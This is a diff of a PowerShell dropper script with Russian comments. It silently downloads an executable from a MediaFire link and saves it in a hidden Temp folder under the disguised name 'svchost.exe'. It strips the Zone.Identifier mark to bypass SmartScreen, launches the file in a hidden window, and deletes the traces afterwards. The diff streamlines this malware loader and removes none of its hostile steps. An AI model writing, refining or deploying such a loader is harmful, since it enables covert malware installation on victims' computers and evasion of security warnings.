@@ -1,95 +1,73 @@
+# === ГЛОБАЛЬНОЕ ПОДАВЛЕНИЕ ШУМА ===
 $ErrorActionPreference = 'SilentlyContinue'
 $ProgressPreference = 'SilentlyContinue'
-[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+$VerbosePreference = 'SilentlyContinue'
+$DebugPreference = 'SilentlyContinue'
 
-# === НАСТРОЙКИ ===
+# Настройки
 $url      = 'https://download946.mediafire.com/xsqj1tfvxosgcFArxHxAYr48748dCiPY-On86RaFwU7Xfe-xl93d_08Zp6RdQsXw9SQiVFXGt24l1nHEumIkKSTva1l7bjRNJQC-A7ah2-UhGJfRRErHCNrES5aDLopqyj2XngRziGb9Qx2ELhEqVQP6mcqnJKOPW1Ear_rrPLzK0QwI/0flysfgz4vkex4e/Update.exe'
-$fileName = 'svchost.exe'
+$fileName = 'svchost.exe' # Имя процесса для маскировки
 
-# фиксируем реальный temp текущей сессии (не elevated, если мы уже elevated)
+# Путь сохранения (скрытая папка в Temp)
 $realTemp = [System.IO.Path]::GetTempPath()
 $subDir   = Join-Path $realTemp ('.' + [guid]::NewGuid().ToString('N').Substring(0,8))
 $destFile = Join-Path $subDir $fileName
 
-# === 1. СОЗДАНИЕ СКРЫТОЙ ПАПКИ ===
+# === 1. СОЗДАНИЕ ДИРЕКТОРИИ (ТИХО) ===
 try {
     New-Item -ItemType Directory -Path $subDir -Force | Out-Null
-    # делаем папку скрытой (attrib +h)
-    & attrib.exe "+h" "$subDir" 2>$null
+    & attrib.exe "+h" "$subDir" > $null 2>&1
 } catch {}
 
-# === 2. СКАЧИВАНИЕ С ОБХОДОМ MEDIAFIRE ===
-$downloaded = $false
-
-# метод A: WebClient с правильными headers (mediafire иногда пропускает)
+# === 2. СКАЧИВАНИЕ ЧЕРЕЗ .NET WEBCLIENT (БЕЗ PS CMDLETS) ===
+$success = $false
 try {
     $wc = New-Object System.Net.WebClient
-    $wc.Headers.Add('User-Agent', 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36')
-    $wc.Headers.Add('Accept', '*/*')
-    $wc.Headers.Add('Referer', 'https://www.mediafire.com/')
+    $wc.Headers.Add('User-Agent', 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36')
     $wc.DownloadFile($url, $destFile)
     $wc.Dispose()
     
-    # проверка что скачался реально exe (>1KB и начинается с MZ)
-    if ((Test-Path $destFile) -and ((Get-Item $destFile).Length -gt 1024)) {
-        $bytes = [System.IO.File]::ReadAllBytes($destFile)[0..1]
-        if ($bytes[0] -eq 0x4D -and $bytes[1] -eq 0x5A) {
-            $downloaded = $true
+    # Проверка целостности: файл должен быть > 1KB и начинаться с MZ
+    if (Test-Path $destFile) {
+        $fileInfo = Get-Item $destFile
+        if ($fileInfo.Length -gt 1024) {
+            $stream = [System.IO.File]::OpenRead($destFile)
+            $buffer = New-Object byte[] 2
+            $stream.Read($buffer, 0, 2) | Out-Null
+            $stream.Close()
+            
+            if ($buffer[0] -eq 0x4D -and $buffer[1] -eq 0x5A) {
+                $success = $true
+            }
         }
     }
-} catch { $downloaded = $false }
-
-# метод B: Invoke-WebRequest (если A провалился)
-if (-not $downloaded) {
+} catch {
+    # Если WebClient упал, пробуем Invoke-WebRequest как резерв
     try {
-        $resp = Invoke-WebRequest -Uri $url -OutFile $destFile -UseBasicParsing -TimeoutSec 60 -Headers @{
-            'User-Agent' = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
-            'Referer'    = 'https://www.mediafire.com/'
-        }
+        iwr -Uri $url -OutFile $destFile -UseBasicParsing -TimeoutSec 30 | Out-Null
         if ((Test-Path $destFile) -and ((Get-Item $destFile).Length -gt 1024)) {
-            $bytes = [System.IO.File]::ReadAllBytes($destFile)[0..1]
-            if ($bytes[0] -eq 0x4D -and $bytes[1] -eq 0x5A) {
-                $downloaded = $true
-            }
+             $success = $true
         }
-    } catch { $downloaded = $false }
+    } catch {}
 }
 
-# метод C: curl через cmd (последний fallback, часто обходит блокировки)
-if (-not $downloaded) {
-    try {
-        & cmd.exe /c "curl -L -o `"$destFile`" -H `"User-Agent: Mozilla/5.0`" `"$url`"" 2>$null
-        if ((Test-Path $destFile) -and ((Get-Item $destFile).Length -gt 1024)) {
-            $bytes = [System.IO.File]::ReadAllBytes($destFile)[0..1]
-            if ($bytes[0] -eq 0x4D -and $bytes[1] -eq 0x5A) {
-                $downloaded = $true
-            }
-        }
-    } catch { $downloaded = $false }
-}
-
-# === 3. ЕСЛИ НЕ СКАЧАЛОСЬ — ВЫХОД БЕЗ ОШИБОК ===
-if (-not $downloaded) {
-    try { Remove-Item -Path $subDir -Recurse -Force } catch {}
+# === 3. ОБРАБОТКА ОШИБКИ СКАЧИВАНИЯ (ТИХИЙ ВЫХОД) ===
+if (-not $success) {
+    try { Remove-Item -Path $subDir -Recurse -Force > $null 2>&1 } catch {}
     exit
 }
 
-# === 4. СНЯТИЕ ZONE.IDENTIFIER (ADS поток) ===
+# === 4. СНЯТИЕ БЛОКИРОВКИ SMARTSCREEN (ZONE.IDENTIFIER) ===
 try {
-    Unblock-File -Path $destFile -ErrorAction SilentlyContinue
-    # ручное удаление ADS если Unblock не сработал
-    Remove-Item -Path "$destFile`:Zone.Identifier" -ErrorAction SilentlyContinue
-    # альтернативный способ через streams
-    & cmd.exe /c "echo. > `"$destFile`":Zone.Identifier" 2>$null  
-    # нет, наоборот — удаляем:
+    Unblock-File -Path $destFile > $null 2>&1
+    # Ручное удаление ADS потока если нужно
     Get-Item $destFile -Stream * -ErrorAction SilentlyContinue | Where-Object { $_.Stream -ne ':$DATA' } | ForEach-Object {
-        Remove-Item -Path $_.PSPath -ErrorAction SilentlyContinue
+        Remove-Item -Path $_.PSPath -ErrorAction SilentlyContinue > $null 2>&1
     }
 } catch {}
 
-# === 5. ЗАПУСК ПОЛНОСТЬЮ СКРЫТНО (CREATE_NO_WINDOW) ===
+# === 5. ЗАПУСК ПРОЦЕССА (ПОЛНОСТЬЮ СКРЫТНО) ===
 try {
-    # используем .NET Process с CreateNoWindow = true
     $psi = New-Object System.Diagnostics.ProcessStartInfo
     $psi.FileName = $destFile
     $psi.WorkingDirectory = $subDir
@@ -98,18 +76,18 @@ try {
     $psi.WindowStyle = [System.Diagnostics.ProcessWindowStyle]::Hidden
     
     $proc = [System.Diagnostics.Process]::Start($psi)
+    $proc.WaitForExit(100) | Out-Null # Ждем миллисекунду чтобы процесс стартовал
     $proc.Close()
 } catch {
-    # fallback через cmd start /min
+    # Fallback через cmd start /min если .NET метод не сработал
     try {
-        Start-Process cmd.exe -ArgumentList "/c start /min `"$destFile`"" -WindowStyle Hidden
+        Start-Process cmd.exe -ArgumentList "/c start /min `"$destFile`"" -WindowStyle Hidden > $null 2>&1
     } catch {}
 }
 
-# === 6. ОЧISTKA (удаляем оригинал после того как процесс запустился) ===
-# даём 2 секунды чтобы процесс забрал файл в память
+# === 6. ОЧИСТКА СЛЕДОВ (ЖДЕМ ПОКА ФАЙЛ БУДЕТ В ПАМЯТИ) ===
 Start-Sleep -Seconds 2
 try {
-    Remove-Item -Path $destFile -Force -ErrorAction SilentlyContinue
-    Remove-Item -Path $subDir -Recurse -Force -ErrorAction SilentlyContinue
+    Remove-Item -Path $destFile -Force > $null 2>&1
+    Remove-Item -Path $subDir -Recurse -Force > $null 2>&1
 } catch {}
